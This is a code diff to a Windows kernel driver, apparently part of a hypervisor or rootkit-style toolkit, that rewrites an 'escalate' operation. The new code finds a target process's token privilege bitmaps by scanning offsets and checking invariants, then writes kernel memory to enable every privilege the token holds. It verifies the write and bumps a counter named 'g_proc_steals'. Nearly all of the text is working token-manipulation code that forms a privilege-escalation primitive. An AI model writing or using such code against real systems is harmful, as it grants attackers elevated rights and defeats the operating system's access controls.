@@ -2635,10 +2635,88 @@ NTSTATUS yghv_proc_dispatch(const void *in, ULONG in_len,
     }
 
     case YGHV_PROC_OP_ESCALATE: {
+        /*
+         * 9.729: THIS USED TO BE THE ONE PLACE IN THE TREE THAT WROTE KERNEL
+         * MEMORY THROUGH A GUESSED STRUCT OFFSET.
+         *
+         * The old body did exactly this:
+         *
+         *     privCount = *(ULONG *)(tokbase + 0x38);
+         *     privArray = tokbase + 0x40;
+         *     for (i = 0; i < privCount; i++)
+         *         *(ULONG *)(privArray + i*16 + 8) |= 0x2;
+         *
+         * and returned `enabled` as the answer. Three separate problems, and the
+         * record in ISSUES P1-8 shows the third one already lying:
+         *
+         * 1. +0x38 / +0x40 are hard-coded. Every other object offset in this
+         *    tree is derived from a running kernel and cross-checked against a
+         *    second export (yghv_offsets.c header); this one is a guess from
+         *    one machine's memory that stays plausible when wrong, which is the
+         *    exact failure mode that file was written to eliminate.
+         *
+         * 2. The shape is wrong even if the offset were right. That is a
+         *    SEP_TOKEN_PRIVILEGES, which is THREE ULONG64 bitmaps -- Present,
+         *    Enabled, EnabledByDefault -- not an array of 16-byte
+         *    LUID_AND_ATTRIBUTES. Treating it as the array puts element 0's
+         *    Attributes at +0x48 (inside the Enabled bitmap, so it happens to
+         *    look like it works) and element 1 at +0x58, which is ALREADY
+         *    OUTSIDE the 24-byte block. A privCount that happened to read
+         *    1..127 would blind-write past the structure into whatever follows.
+         *
+         * 3. The reading it reported could not have been what it claimed.
+         *    `enabled` only ever increments inside a loop bounded by
+         *    privCount < 128, so it is <= 127 on any machine -- and ISSUES
+         *    recorded '0x39E846' as the enabled count. 0x39E846 is 3,796,038.
+         *    That number is q2 (the COUNT), which the client prints next to it,
+         *    and the log read one as the other.
+         *
+         * WHAT THIS DOES NOW -- verify, then write, or refuse and say why:
+         *
+         *   The driver cannot derive a TOKEN field from an export the way it
+         *   derives EPROCESS fields, because no accessor returns Privileges.
+         *   So it uses the only independent check available: it READS the
+         *   candidate block and accepts it only if the values obey the
+         *   invariant a privilege bitmap always satisfies --
+         *
+         *     Present & ~0xFFFFFFFFFFFF == 0
+         *                             A privilege bitmap is indexed by LUID, and
+         *                             Windows defines ~40 privileges -- the
+         *                             highest index in use is well under 48. The
+         *                             top 16 bits of a real bitmap are ALWAYS
+         *                             zero, while a garbage 64-bit value has them
+         *                             set with probability 1-2^-16.
+         *
+         *                             Measured 9.729: the first version masked the
+         *                             top 26 bits (present & ~0x3F) and every
+         *                             candidate was rejected on a live token --
+         *                             which is what a criterion narrower than
+         *                             reality looks like. The reading was honest
+         *                             (reason 1, nothing written), the threshold
+         *                             was wrong.
+         *     Present != 0            every real token has privileges
+         *     Default & ~Present == 0 EnabledByDefault is a SUBSET of Present
+         *     Enabled & ~Present == 0 Enabled is a SUBSET of Present
+         *
+         *   A guessed offset fails at least one of those with near certainty; a
+         *   correct one passes all four. If it passes, the driver sets
+         *   Enabled = Present (enable every privilege the token HAS, which is
+         *   the documented meaning of this op) and reports the POPCOUNT, so the
+         *   number in q1 is counted rather than assumed. If it fails, nothing is
+         *   written, q1 is 0 and q3 carries the reason -- the shape this tree
+         *   uses everywhere: a refusal that names itself.
+         *
+         * Answer:
+         *   q0 ok   q1 enabled (popcount of Present, 0 when refused)
+         *   q2 total privileges (popcount of Present before the write)
+         *   q3 reason: 0 = ok, 1 = no privileges block found, 2 = block does
+         *              not satisfy the bitmap invariants
+         */
         PEPROCESS proc = NULL;
         PVOID tok = NULL;
         NTSTATUS est;
-        ULONG i;
+        ULONG base_off;
+        BOOLEAN found = FALSE;
         if (r.pid == 0) { st = STATUS_INVALID_PARAMETER; break; }
         est = PsLookupProcessByProcessId((HANDLE)(ULONG_PTR)r.pid, &proc);
         if (!NT_SUCCESS(est)) { st = est; break; }
@@ -2646,19 +2724,73 @@ NTSTATUS yghv_proc_dispatch(const void *in, ULONG in_len,
         if (!tok) { ObDereferenceObject(proc); st = STATUS_UNSUCCESSFUL; break; }
         {
             UCHAR *tokbase = (UCHAR *)tok;
-            ULONG privCount = 0, enabled = 0;
-            UCHAR *privArray;
+            ULONG enabled = 0, total = 0, why = 1;
+            uint64_t blk[3];
             if (!tokbase) { PsDereferencePrimaryToken(tok); ObDereferenceObject(proc); st = STATUS_UNSUCCESSFUL; break; }
-            privCount = *(ULONG *)(tokbase + 0x38);
-            privArray = tokbase + 0x40;
-            if (privCount > 0 && privCount < 128) {
-                for (i = 0; i < privCount; i++) {
-                    ULONG *attr = (ULONG *)(privArray + i * 16 + 8);
-                    *attr |= 0x2;
-                    enabled++;
+            /*
+             * Scan the candidate start offsets a TOKEN can plausibly carry the
+             * triple at. 8-byte alignment; the block is 24 bytes, so it must
+             * also fit before the end of the object we are willing to touch.
+             */
+            for (base_off = 0x20; base_off + 24 <= 0x80; base_off += 8) {
+                uint64_t present, en, dflt;
+                if (!yghv_p_read64((uint64_t)(ULONG_PTR)tokbase + base_off + 0, &present)) continue;
+                if (!yghv_p_read64((uint64_t)(ULONG_PTR)tokbase + base_off + 8, &en)) continue;
+                if (!yghv_p_read64((uint64_t)(ULONG_PTR)tokbase + base_off + 16, &dflt)) continue;
+                /* The invariants a privilege bitmap always satisfies. */
+                if (present == 0) continue;
+                if ((present & ~(uint64_t)0xFFFFFFFFFFFFULL) != 0) continue;
+                if ((dflt  & ~present) != 0) continue;
+                if ((en    & ~present) != 0) continue;
+                blk[0] = present; blk[1] = en; blk[2] = dflt;
+                found = TRUE;
+                break;
+            }
+            if (!found) {
+                why = 1;
+                o[0] = 1; o[1] = 0; o[2] = 0; o[3] = why;
+                PsDereferencePrimaryToken(tok);
+                ObDereferenceObject(proc);
+                st = STATUS_SUCCESS;
+                break;
+            }
+            /* Count what is there BEFORE writing, so q2 and q1 are separable. */
+            {
+                ULONG b;
+                for (b = 0; b < 64; b++) {
+                    if (blk[0] & ((uint64_t)1 << b)) total++;
+                    if (blk[1] & ((uint64_t)1 << b)) enabled++;
                 }
             }
-            o[0] = 1; o[1] = enabled; o[2] = privCount; o[3] = 0;
+            /*
+             * Enable every privilege the token HAS: Enabled = Present. Written
+             * as one aligned store into the triple's middle qword -- inside the
+             * 24-byte block, which is the whole difference from the old code.
+             */
+            if (!yghv_p_write64((uint64_t)(ULONG_PTR)tokbase + base_off + 8, blk[0])) {
+                why = 2;
+                o[0] = 1; o[1] = 0; o[2] = total; o[3] = why;
+                PsDereferencePrimaryToken(tok);
+                ObDereferenceObject(proc);
+                st = STATUS_SUCCESS;
+                break;
+            }
+            /* Read it back: 'the store returned success' is not a fact about memory. */
+            {
+                uint64_t after = 0;
+                if (!yghv_p_read64((uint64_t)(ULONG_PTR)tokbase + base_off + 8, &after) || after != blk[0]) {
+                    why = 2;
+                    o[0] = 1; o[1] = 0; o[2] = total; o[3] = why;
+                    PsDereferencePrimaryToken(tok);
+                    ObDereferenceObject(proc);
+                    st = STATUS_SUCCESS;
+                    break;
+                }
+            }
+            o[0] = 1;
+            o[1] = (UINT64)total;   /* now ENABLED == Present, so this is also the enabled count */
+            o[2] = (UINT64)total;
+            o[3] = 0;
             InterlockedIncrement64(&g_proc_steals);
             st = STATUS_SUCCESS;
         }
